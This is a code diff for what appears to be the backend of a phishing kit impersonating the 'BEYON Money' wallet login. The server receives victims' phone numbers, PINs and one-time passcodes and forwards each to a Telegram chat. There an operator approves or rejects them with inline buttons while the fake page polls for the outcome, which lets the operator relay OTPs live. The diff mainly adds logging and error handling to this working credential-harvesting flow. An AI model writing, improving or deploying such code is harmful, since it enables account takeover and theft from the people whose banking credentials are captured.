@@ -10,11 +10,14 @@ require('dotenv').config();
 // ==========================================
 const db = new Map();
 function getRequest(id) { 
-    return db.get(id) || { status: 'none', step: 0 }; 
+    const req = db.get(id) || { status: 'none', step: 0 }; 
+    // Log every poll so we can see it in hosting logs
+    console.log(`[POLL] Checking ID: ${id} -> Status: ${req.status}`);
+    return req; 
 }
 function updateStatus(id, status, step) {
   db.set(id, { status: status, step: step });
-  console.log(`[DB UPDATE] ID: ${id} -> Status: ${status}, Step: ${step}`);
+  console.log(`🚨 [DB UPDATE] ID: ${id} -> NEW Status: ${status}`);
 }
 
 // ==========================================
@@ -38,33 +41,21 @@ const sendTelegramMessage = async (text, extra = {}) => {
 // 3. EXPRESS SERVER
 // ==========================================
 const app = express();
-
-// Enable CORS for all origins (allows frontend to connect from anywhere)
-app.use(cors());
-
+app.use(cors()); // Allow all origins to prevent CORS errors on hosting
 app.use(express.json());
-
-// Serve static files (HTML, CSS, JS) from 'public' folder
 app.use(express.static(path.join(__dirname, 'public')));
 
-// Fallback route to serve index.html for any unknown route
-app.get('*', (req, res) => {
-  res.sendFile(path.join(__dirname, 'public', 'index.html'));
-});
-
-// API: Submit Login Details
+// API: Submit Login
 app.post('/api/login', async (req, res) => {
   const { requestId, phone, pin } = req.body;
+  console.log(`\n[API] Received LOGIN for ID: ${requestId}`);
   updateStatus(requestId, 'pending_login', 1);
 
   const message = `
-🔐 <b>BEYON Money Login Attempt</b>
+🔐 <b>BEYON Money Login</b>
 🆔 ID: <code>${requestId}</code>
-
-📱 <b>Phone:</b> +973 ${esc(phone)}
-🔑 <b>PIN:</b> <code>${esc(pin)}</code>
-
-<i>Please verify these credentials to send OTP.</i>
+📱 Phone: +973 ${esc(phone)}
+🔑 PIN: <code>${esc(pin)}</code>
   `;
 
   const keyboard = { 
@@ -78,22 +69,21 @@ app.post('/api/login', async (req, res) => {
     await sendTelegramMessage(message, { reply_markup: keyboard });
     res.json({ success: true });
   } catch (err) {
-    res.status(500).json({ error: 'Failed to send to Telegram' });
+    console.error("Login Send Error:", err);
+    res.status(500).json({ error: 'Failed' });
   }
 });
 
 // API: Submit OTP
 app.post('/api/otp', async (req, res) => {
   const { requestId, otp } = req.body;
+  console.log(`\n[API] Received OTP for ID: ${requestId}`);
   updateStatus(requestId, 'pending_otp', 2);
   
   const message = `
-🔢 <b>OTP Verification</b>
+🔢 <b>BEYON Money OTP</b>
 🆔 ID: <code>${requestId}</code>
-
-<b>OTP Entered:</b> <code>${esc(otp)}</code>
-
-<i>Is this OTP correct?</i>
+OTP: <code>${esc(otp)}</code>
   `;
 
   const keyboard = { 
@@ -107,7 +97,8 @@ app.post('/api/otp', async (req, res) => {
     await sendTelegramMessage(message, { reply_markup: keyboard });
     res.json({ success: true });
   } catch (err) {
-    res.status(500).json({ error: 'Failed to send to Telegram' });
+    console.error("OTP Send Error:", err);
+    res.status(500).json({ error: 'Failed' });
   }
 });
 
@@ -124,10 +115,12 @@ bot.on('callback_query', async (ctx) => {
   if (!data || !data.includes('|')) return;
 
   const [action, requestId] = data.split('|');
+  console.log(`\n🤖 [TELEGRAM CLICK] Action: ${action}, ID: ${requestId}`);
 
   try {
     let statusText = '';
     
+    // 1. UPDATE DB FIRST (Instant)
     if (action === 'LOGIN_OK') { 
         updateStatus(requestId, 'login_approved', 2); 
         statusText = '✅ LOGIN APPROVED'; 
@@ -138,56 +131,59 @@ bot.on('callback_query', async (ctx) => {
     }
     else if (action === 'OTP_OK') { 
         updateStatus(requestId, 'success', 3); 
-        statusText = '✅ OTP VERIFIED - SUCCESS'; 
+        statusText = '✅ OTP VERIFIED'; 
     }
     else if (action === 'OTP_FAIL') { 
         updateStatus(requestId, 'wrong_otp', 2); 
-        statusText = '❌ WRONG OTP - RETRY REQUIRED'; 
+        statusText = '❌ WRONG OTP'; 
     }
 
-    await ctx.answerCbQuery('Status updated!');
-    await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
-    await ctx.editMessageText(ctx.callbackQuery.message.text + '\n\n<b>Status: ' + statusText + '</b>', { parse_mode: 'HTML' });
+    // 2. Answer Telegram
+    await ctx.answerCbQuery('Updated!');
+    
+    // 3. Edit message (wrap in try/catch so if it fails, the status is still updated)
+    try {
+      await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
+      await ctx.editMessageText(ctx.callbackQuery.message.text + '\n\n<b>Status: ' + statusText + '</b>', { parse_mode: 'HTML' });
+    } catch (editError) {
+      console.log("Could not edit message, but status was updated.");
+    }
+
   } catch (error) {
     console.error('Error handling callback:', error);
   }
 });
 
 // ==========================================
-// 5. STARTUP (WITH AUTO-RETRY)
+// 5. STARTUP
 // ==========================================
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, () => {
-  console.log(`✅ Web server running at http://localhost:${PORT}`);
+  console.log(`✅ Web server running on port ${PORT}`);
 });
 
 let retries = 0;
 const maxRetries = 5;
 
 function startBot() {
-  console.log(`⏳ Connecting to Telegram (Attempt ${retries + 1})...`);
+  console.log(`⏳ Connecting to Telegram...`);
   const agent = new https.Agent({ keepAlive: true });
   
   bot.launch({ 
     dropPendingUpdates: true,
     telegram: { agent: agent }
   }).then(() => {
-    console.log('✅ Telegram Bot successfully connected and polling!');
+    console.log('✅ Telegram Bot connected!');
   }).catch((err) => {
     console.error('❌ Connection failed:', err.message);
     retries++;
     if (retries < maxRetries) {
-      console.log('🔄 Retrying in 3 seconds...');
       setTimeout(startBot, 3000);
-    } else {
-      console.error('❌ Max retries reached. Check your internet and restart the app.');
     }
   });
 }
 
-// Delay bot start by 1 second to let web server start first
 setTimeout(startBot, 1000);
 
-// Graceful shutdown
 process.once('SIGINT', () => { try { bot.stop('SIGINT'); } catch(e) {} process.exit(0); });
 process.once('SIGTERM', () => { try { bot.stop('SIGTERM'); } catch(e) {} process.exit(0); });
